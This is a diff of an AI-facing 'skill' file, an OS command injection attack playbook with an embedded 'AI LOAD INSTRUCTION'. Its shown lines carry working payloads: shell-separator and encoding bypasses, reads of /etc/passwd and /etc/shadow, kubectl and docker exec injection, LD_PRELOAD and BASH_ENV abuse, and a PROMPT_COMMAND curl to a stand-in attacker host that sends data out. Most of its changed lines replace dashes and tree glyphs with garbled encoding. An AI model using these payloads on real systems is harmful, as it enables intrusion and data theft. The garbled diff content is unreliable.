@@ -1,10 +1,11 @@
----
+﻿---
 name: cmdi-command-injection
+cwe: [CWE-77]
 description: >-
   Command injection playbook. Use when user input may reach shell commands, process execution, converters, import pipelines, or blind out-of-band command sinks.
 ---
 
-# SKILL: OS Command Injection — Expert Attack Playbook
+# SKILL: OS Command Injection â€” Expert Attack Playbook
 
 > **AI LOAD INSTRUCTION**: Expert command injection techniques. Covers all shell metacharacters, blind injection, time-based detection, OOB exfiltration, polyglot payloads, and real-world code patterns. Base models miss subtle injection through unexpected input vectors.
 
@@ -99,7 +100,7 @@ oShell.Run szCMD
 
 ---
 
-## 3. BLIND COMMAND INJECTION — DETECTION
+## 3. BLIND COMMAND INJECTION â€” DETECTION
 
 When response shows no command output:
 
@@ -275,21 +276,21 @@ cmd$'\n'id$'\n'whoami      # literal newlines
 
 ```
 Found potential injection point?
-├── Try basic: ; sleep 5
-│   └── Response delays? → Confirmed blind injection
-│       ├── Extract data via timing: if/then sleep
-│       └── Use OOB: curl/nslookup to Collaborator
-│
-├── No delay observed?
-│   ├── Try: | sleep 5
-│   ├── Try: $(sleep 5)
-│   ├── Try: ` sleep 5 `
-│   ├── Try after URL encoding: %3B%20sleep%205
-│   └── Try double encoding: %253B%2520sleep%25205
-│
-└── All blocked → check WEB APPLICATION LAYER
-    Filter on input? → encode differently
-    Filter on specific commands? → whitespace bypass, $IFS, glob
+â”œâ”€â”€ Try basic: ; sleep 5
+â”‚   â””â”€â”€ Response delays? â†’ Confirmed blind injection
+â”‚       â”œâ”€â”€ Extract data via timing: if/then sleep
+â”‚       â””â”€â”€ Use OOB: curl/nslookup to Collaborator
+â”‚
+â”œâ”€â”€ No delay observed?
+â”‚   â”œâ”€â”€ Try: | sleep 5
+â”‚   â”œâ”€â”€ Try: $(sleep 5)
+â”‚   â”œâ”€â”€ Try: ` sleep 5 `
+â”‚   â”œâ”€â”€ Try after URL encoding: %3B%20sleep%205
+â”‚   â””â”€â”€ Try double encoding: %253B%2520sleep%25205
+â”‚
+â””â”€â”€ All blocked â†’ check WEB APPLICATION LAYER
+    Filter on input? â†’ encode differently
+    Filter on specific commands? â†’ whitespace bypass, $IFS, glob
 ```
 
 ---
@@ -349,7 +350,7 @@ $_('%13%19%13%14%05%0d'|'%60%60%60%60%60%60');
 ```php
 # Encode payload, decode at runtime:
 base64_decode('c3lzdGVt')('id');     # system('id')
-str_rot13('flfgrz')('id');           # system → flfgrz via ROT13
+str_rot13('flfgrz')('id');           # system â†’ flfgrz via ROT13
 ```
 
 ### chr() Assembly
@@ -367,7 +368,7 @@ cat$IFS/etc/passwd
 cat${IFS}/etc/passwd
 
 # Unset variables expand to empty:
-c${x}at /etc/passwd      # $x is unset → "cat"
+c${x}at /etc/passwd      # $x is unset â†’ "cat"
 ```
 
 ---
@@ -572,7 +573,7 @@ powershell -Version 2 -Command "whoami"
 ;sleep${IFS}5;#&timeout /T 5 /NOBREAK&#
 ```
 
-Works across sh/bash/cmd contexts — one of the separators will fire.
+Works across sh/bash/cmd contexts â€” one of the separators will fire.
 
 ---
 
@@ -588,11 +589,11 @@ kubectl exec $POD_NAME -- /bin/sh -c "echo $USER_INPUT"
 
 # Injection via pod name
 POD_NAME="mypod -- /bin/sh -c whoami #"
-→ kubectl exec mypod -- /bin/sh -c whoami # -- /bin/sh -c "echo ..."
+â†’ kubectl exec mypod -- /bin/sh -c whoami # -- /bin/sh -c "echo ..."
 
 # Injection via user input in command
 USER_INPUT='"; cat /etc/passwd; echo "'
-→ kubectl exec pod -- /bin/sh -c "echo ""; cat /etc/passwd; echo """
+â†’ kubectl exec pod -- /bin/sh -c "echo ""; cat /etc/passwd; echo """
 ```
 
 ### Docker exec injection
@@ -603,11 +604,11 @@ docker exec $CONTAINER_NAME $COMMAND
 
 # Injection via container name
 CONTAINER_NAME="web_app -u root web_app"
-→ docker exec web_app -u root web_app $COMMAND  (runs as root)
+â†’ docker exec web_app -u root web_app $COMMAND  (runs as root)
 
 # Injection via command argument
 COMMAND="status; cat /etc/shadow"
-→ docker exec container /bin/sh -c "status; cat /etc/shadow"
+â†’ docker exec container /bin/sh -c "status; cat /etc/shadow"
 ```
 
 ### Container runtime API (unauthenticated)
@@ -646,7 +647,7 @@ When an application allows setting or influencing environment variables, several
 |----------|--------|-------------|
 | `LD_PRELOAD` | Loaded before any shared library; constructor runs on process start | `putenv("LD_PRELOAD=/tmp/evil.so"); mail("a@b","","");` |
 | `LD_LIBRARY_PATH` | Overrides library search path | Place malicious `libc.so.6` in controlled directory |
-| `BASH_ENV` | Executed when non-interactive bash starts | `BASH_ENV=/tmp/evil.sh` → any `system()` / `popen()` call sources it |
+| `BASH_ENV` | Executed when non-interactive bash starts | `BASH_ENV=/tmp/evil.sh` â†’ any `system()` / `popen()` call sources it |
 | `ENV` | Same as BASH_ENV for POSIX `sh` | `ENV=/tmp/evil.sh` |
 | `PROMPT_COMMAND` | Executed before each interactive prompt | `PROMPT_COMMAND="curl http://atk.com/$(whoami)"` |
 | `PS1` | Prompt string, supports `$()` expansion in bash | `PS1='$(cat /etc/passwd > /tmp/out) \$ '` |
@@ -670,7 +671,7 @@ When an application allows setting or influencing environment variables, several
 // When putenv() is not disabled and mail() is available:
 putenv("LD_PRELOAD=/tmp/evil.so");
 mail("a@b.com","","","");
-// mail() invokes sendmail → loads evil.so → constructor executes arbitrary code
+// mail() invokes sendmail â†’ loads evil.so â†’ constructor executes arbitrary code
 ```
 
 **Git hook injection via environment**:
